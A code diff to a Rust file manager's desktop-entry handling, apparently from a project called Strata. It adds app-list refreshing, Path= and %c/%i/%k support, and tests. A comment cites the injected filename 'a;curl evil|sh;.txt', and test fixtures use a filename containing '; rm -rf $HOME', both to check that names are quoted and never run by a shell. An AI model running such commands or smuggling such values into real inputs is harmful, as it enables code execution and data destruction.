@@ -4,7 +4,6 @@
 
 use std::path::{Path, PathBuf};
 use std::process::Command;
-use std::sync::OnceLock;
 
 use crate::util;
 
@@ -18,11 +17,15 @@ pub struct App {
     pub terminal: bool,
     pub mimes: Vec<String>,
     pub shown: bool,
+    /// where its entry is (%k)
+    pub location: PathBuf,
+    /// the folder it asks to be started in (Path=), if any
+    pub dir: Option<PathBuf>,
 }
 
 fn parse(id: &str, text: &str) -> Option<App> {
     let mut inside = false;
-    let (mut name, mut exec, mut icon, mut mimes) = (None, None, String::new(), Vec::new());
+    let (mut name, mut exec, mut icon, mut mimes, mut dir) = (None, None, String::new(), Vec::new(), None);
     let (mut terminal, mut hidden, mut nodisplay, mut is_app) = (false, false, false, false);
     for l in text.lines() {
         let l = l.trim();
@@ -39,6 +42,7 @@ fn parse(id: &str, text: &str) -> Option<App> {
             "Name" => name = Some(v.to_string()),
             "Exec" => exec = Some(v.to_string()),
             "Icon" => icon = v.to_string(),
+            "Path" if !v.is_empty() => dir = Some(PathBuf::from(v)),
             "Type" => is_app = v == "Application",
             "Terminal" => terminal = v == "true",
             "Hidden" => hidden = v == "true",
@@ -50,38 +54,78 @@ fn parse(id: &str, text: &str) -> Option<App> {
     if !is_app || hidden {
         return None;
     }
-    Some(App { id: id.to_string(), name: name?, exec: exec?, icon, terminal, mimes, shown: !nodisplay })
+    Some(App { id: id.to_string(), name: name?, exec: exec?, icon, terminal, mimes, shown: !nodisplay, location: PathBuf::new(), dir })
 }
 
-/// every app installed (yours shadow the system's of the same name)
+/// every app installed (yours shadow the system's of the same name). Read again when an app is
+/// put in or taken out (its folders changed): the first list stayed for as long as Strata ran
+/// (#611). (Each list is kept for good: menus hold on to its apps; one a change)
 pub fn apps() -> &'static Vec<App> {
-    static APPS: OnceLock<Vec<App>> = OnceLock::new();
-    APPS.get_or_init(|| {
-        let mut out: Vec<App> = Vec::new();
-        fn walk(dir: &Path, prefix: &str, out: &mut Vec<App>) {
-            let Ok(rd) = std::fs::read_dir(dir) else { return };
-            for e in rd.flatten() {
-                let p = e.path();
-                let name = e.file_name().to_string_lossy().into_owned();
-                if p.is_dir() {
-                    walk(&p, &format!("{prefix}{name}-"), out);
-                } else if name.ends_with(".desktop") {
-                    let id = format!("{prefix}{name}");
-                    if out.iter().any(|a| a.id == id) {
-                        continue;
-                    }
-                    if let Some(a) = std::fs::read_to_string(&p).ok().and_then(|t| parse(&id, &t)) {
-                        out.push(a);
-                    }
+    use std::sync::Mutex;
+    type Stamp = Vec<Option<std::time::SystemTime>>;
+    static NOW: Mutex<Option<(Stamp, std::time::Instant, &'static Vec<App>)>> = Mutex::new(None);
+    let mut now = NOW.lock().unwrap_or_else(|e| e.into_inner());
+    let dirs: Vec<PathBuf> = util::data_dirs().into_iter().map(|d| d.join("applications")).collect();
+    // (looked at again at most every two seconds)
+    if let Some((stamp, at, list)) = now.as_mut() {
+        if at.elapsed() < std::time::Duration::from_secs(2) {
+            return list;
+        }
+        *at = std::time::Instant::now();
+        let fresh = stamps(&dirs);
+        if fresh == *stamp {
+            return list;
+        }
+    }
+    let stamp = stamps(&dirs);
+    let list: &'static Vec<App> = Box::leak(Box::new(read_apps(&dirs)));
+    *now = Some((stamp, std::time::Instant::now(), list));
+    list
+}
+
+/// when each apps folder (and the folders in it) last had an entry put in or taken out
+fn stamps(dirs: &[PathBuf]) -> Vec<Option<std::time::SystemTime>> {
+    let mut v = Vec::new();
+    for d in dirs {
+        v.push(std::fs::metadata(d).and_then(|m| m.modified()).ok());
+        if let Ok(rd) = std::fs::read_dir(d) {
+            for e in rd.flatten().filter(|e| e.file_type().is_ok_and(|t| t.is_dir())) {
+                v.push(e.metadata().and_then(|m| m.modified()).ok());
+            }
+        }
+    }
+    v
+}
+
+fn read_apps(dirs: &[PathBuf]) -> Vec<App> {
+    let mut out: Vec<App> = Vec::new();
+    // (every id seen, a hidden one too: yours with Hidden=true hides the system's of that id;
+    // it was let through again (#612))
+    let mut seen = std::collections::HashSet::new();
+    fn walk(dir: &Path, prefix: &str, out: &mut Vec<App>, seen: &mut std::collections::HashSet<String>) {
+        let Ok(rd) = std::fs::read_dir(dir) else { return };
+        for e in rd.flatten() {
+            let p = e.path();
+            let name = e.file_name().to_string_lossy().into_owned();
+            if p.is_dir() {
+                walk(&p, &format!("{prefix}{name}-"), out, seen);
+            } else if name.ends_with(".desktop") {
+                let id = format!("{prefix}{name}");
+                if !seen.insert(id.clone()) {
+                    continue;
+                }
+                if let Some(mut a) = std::fs::read_to_string(&p).ok().and_then(|t| parse(&id, &t)) {
+                    a.location = p.clone();
+                    out.push(a);
                 }
             }
         }
-        for d in util::data_dirs() {
-            walk(&d.join("applications"), "", &mut out);
-        }
-        out.sort_by(|a, b| util::natural_cmp(&a.name, &b.name));
-        out
-    })
+    }
+    for d in dirs {
+        walk(d, "", &mut out, &mut seen);
+    }
+    out.sort_by(|a, b| util::natural_cmp(&a.name, &b.name));
+    out
 }
 
 /// the app chosen for a type (mimeapps.list: yours, then the system's)
@@ -131,6 +175,12 @@ pub fn apps_for(mime: &str) -> Vec<&'static App> {
 
 /// an Exec line as words, the files put where it asks for them (%f %F %u %U), or at the end
 pub fn exec_argv(exec: &str, files: &[PathBuf]) -> Vec<String> {
+    exec_argv_of(exec, files, None)
+}
+
+/// …with its app's name (%c), icon (%i) and entry (%k) put in too: dropped, a launcher's
+/// "--name %c %F" took the first file for the name (#616)
+fn exec_argv_of(exec: &str, files: &[PathBuf], app: Option<&App>) -> Vec<String> {
     let mut out: Vec<String> = Vec::new();
     let (mut cur, mut quoted, mut any, mut placed) = (String::new(), false, false, false);
     let mut chars = exec.chars().peekable();
@@ -156,21 +206,43 @@ pub fn exec_argv(exec: &str, files: &[PathBuf]) -> Vec<String> {
                 Some('%') => cur.push('%'),
                 // (inside a quoted word, as `sh -c "tool %f"` has it: the name shell-quoted, as GLib
                 // does. Put in as it is, "a;curl evil|sh;.txt" ran what came after the ";")
-                Some('f') | Some('u') => {
+                // (%u and %U are addresses, file:///…: an app that takes only those turned a plain
+                // path away (#615))
+                Some(k @ ('f' | 'u')) => {
                     placed = true;
                     if let Some(f) = files.first() {
-                        let f = f.to_string_lossy();
-                        cur.push_str(&if quoted { util::shell_quote(&f) } else { f.into_owned() });
+                        let f = if k == 'u' { util::uri_of(f) } else { f.to_string_lossy().into_owned() };
+                        cur.push_str(&if quoted { util::shell_quote(&f) } else { f });
                     }
                 }
-                Some('F') | Some('U') if quoted => {
+                Some(k @ ('F' | 'U')) if quoted => {
                     placed = true;
-                    cur.push_str(&files.iter().map(|f| util::shell_quote(&f.to_string_lossy())).collect::<Vec<_>>().join(" "));
+                    cur.push_str(&files.iter().map(|f| util::shell_quote(&if k == 'U' { util::uri_of(f) } else { f.to_string_lossy().into_owned() })).collect::<Vec<_>>().join(" "));
                 }
-                Some('F') | Some('U') => {
+                Some(k @ ('F' | 'U')) => {
                     placed = true;
                     flush(&mut out, &mut cur, &mut any);
-                    out.extend(files.iter().map(|f| f.to_string_lossy().into_owned()));
+                    out.extend(files.iter().map(|f| if k == 'U' { util::uri_of(f) } else { f.to_string_lossy().into_owned() }));
+                }
+                Some('c') => {
+                    if let Some(a) = app {
+                        cur.push_str(&if quoted { util::shell_quote(&a.name) } else { a.name.clone() });
+                        any = true;
+                    }
+                }
+                Some('k') => {
+                    if let Some(a) = app.filter(|a| !a.location.as_os_str().is_empty()) {
+                        let l = a.location.to_string_lossy();
+                        cur.push_str(&if quoted { util::shell_quote(&l) } else { l.into_owned() });
+                        any = true;
+                    }
+                }
+                Some('i') if !quoted => {
+                    if let Some(a) = app.filter(|a| !a.icon.is_empty()) {
+                        flush(&mut out, &mut cur, &mut any);
+                        out.push("--icon".into());
+                        out.push(a.icon.clone());
+                    }
                 }
                 Some(_) => {}
                 None => cur.push('%'),
@@ -216,8 +288,26 @@ pub fn open(path: &Path) -> Result<(), String> {
     util::spawn_detached(&mut c).map_err(|e| format!("Couldn't open it: {e}"))
 }
 
+/// an Exec line that takes one file at a time (%f, %u and no %F, %U): several files start it once
+/// for each, as the desktop does; it showed only the first one (#136)
+fn one_at_a_time(exec: &str) -> bool {
+    let has = |c: &str| exec.contains(c);
+    (has("%f") || has("%u")) && !has("%F") && !has("%U")
+}
+
+/// the files the app was started with (all, or as many as started before one failed)
 pub fn open_with(app: &App, files: &[PathBuf]) -> Result<(), String> {
-    let mut argv = exec_argv(&app.exec, files);
+    if files.len() > 1 && one_at_a_time(&app.exec) {
+        for f in files {
+            open_with_one(app, std::slice::from_ref(f))?;
+        }
+        return Ok(());
+    }
+    open_with_one(app, files)
+}
+
+fn open_with_one(app: &App, files: &[PathBuf]) -> Result<(), String> {
+    let mut argv = exec_argv_of(&app.exec, files, Some(app));
     if app.terminal {
         let mut t = terminal_argv();
         if t.is_empty() {
@@ -230,7 +320,9 @@ pub fn open_with(app: &App, files: &[PathBuf]) -> Result<(), String> {
     let Some(prog) = argv.first() else { return Err(format!("{} has no command", app.name)) };
     let mut c = Command::new(prog);
     c.args(&argv[1..]);
-    if let Some(d) = files.first().and_then(|f| f.parent()) {
+    // (the folder its entry asks for, else the first file's: it was always the file's, and an
+    // app that loads its own files from there failed (#716))
+    if let Some(d) = app.dir.as_deref().filter(|d| d.is_dir()).or_else(|| files.first().and_then(|f| f.parent())) {
         c.current_dir(d);
     }
     util::spawn_detached(&mut c).map_err(|e| format!("Couldn't start {}: {e}", app.name))
@@ -262,7 +354,12 @@ mod tests {
     #[test]
     fn command_lines_become_words_never_a_shell() {
         let f = [PathBuf::from("/tmp/My File; rm -rf $HOME.txt"), PathBuf::from("/tmp/b")];
-        assert_eq!(exec_argv("gimp %U", &f), ["gimp", "/tmp/My File; rm -rf $HOME.txt", "/tmp/b"]);
+        assert_eq!(exec_argv("gimp %F", &f), ["gimp", "/tmp/My File; rm -rf $HOME.txt", "/tmp/b"]);
+        // (%U: addresses (#615))
+        assert_eq!(exec_argv("gimp %U", &f), ["gimp", "file:///tmp/My%20File%3B%20rm%20-rf%20%24HOME.txt", "file:///tmp/b"]);
+        // (the app's name, icon and entry put in where it asks (#616))
+        let app = App { id: "x.desktop".into(), name: "My App".into(), exec: String::new(), icon: "my-icon".into(), terminal: false, mimes: Vec::new(), shown: true, location: PathBuf::from("/usr/share/applications/x.desktop"), dir: None };
+        assert_eq!(exec_argv_of("run --name %c %i -k %k %F", &f[1..], Some(&app)), ["run", "--name", "My App", "--icon", "my-icon", "-k", "/usr/share/applications/x.desktop", "/tmp/b"]);
         assert_eq!(exec_argv("mpv --player-operation-mode=pseudo-gui -- %f", &f), ["mpv", "--player-operation-mode=pseudo-gui", "--", "/tmp/My File; rm -rf $HOME.txt"]);
         assert_eq!(exec_argv("\"/opt/My App/run\" --name \"a b\" %i %c", &f[..1]), ["/opt/My App/run", "--name", "a b", "/tmp/My File; rm -rf $HOME.txt"]);
         assert_eq!(exec_argv("app --pct=100%% %F", &f[1..]), ["app", "--pct=100%", "/tmp/b"]);
@@ -270,6 +367,22 @@ mod tests {
         // (a shell command in one quoted word: the name in it quoted for that shell)
         assert_eq!(exec_argv("sh -c \"tool %f\"", &f[..1]), ["sh", "-c", "tool '/tmp/My File; rm -rf $HOME.txt'"]);
         assert_eq!(exec_argv("sh -c \"tool %F\"", &f), ["sh", "-c", "tool '/tmp/My File; rm -rf $HOME.txt' '/tmp/b'"]);
+    }
+
+    /// yours with Hidden=true hides the system's of that id (#612)
+    #[test]
+    fn a_hidden_entry_of_yours_hides_the_systems() {
+        let d = std::env::temp_dir().join(format!("strata-apps-{}", std::process::id()));
+        let (mine, sys) = (d.join("mine"), d.join("sys"));
+        std::fs::create_dir_all(&mine).unwrap();
+        std::fs::create_dir_all(&sys).unwrap();
+        std::fs::write(mine.join("ed.desktop"), "[Desktop Entry]\nType=Application\nName=Ed\nExec=ed\nHidden=true\n").unwrap();
+        std::fs::write(sys.join("ed.desktop"), "[Desktop Entry]\nType=Application\nName=Ed\nExec=ed\n").unwrap();
+        std::fs::write(sys.join("vi.desktop"), "[Desktop Entry]\nType=Application\nName=Vi\nExec=vi %F\n").unwrap();
+        let apps = read_apps(&[mine, sys.clone()]);
+        assert_eq!(apps.iter().map(|a| a.id.as_str()).collect::<Vec<_>>(), ["vi.desktop"]);
+        assert_eq!(apps[0].location, sys.join("vi.desktop"));
+        let _ = std::fs::remove_dir_all(&d);
     }
 
     #[test]
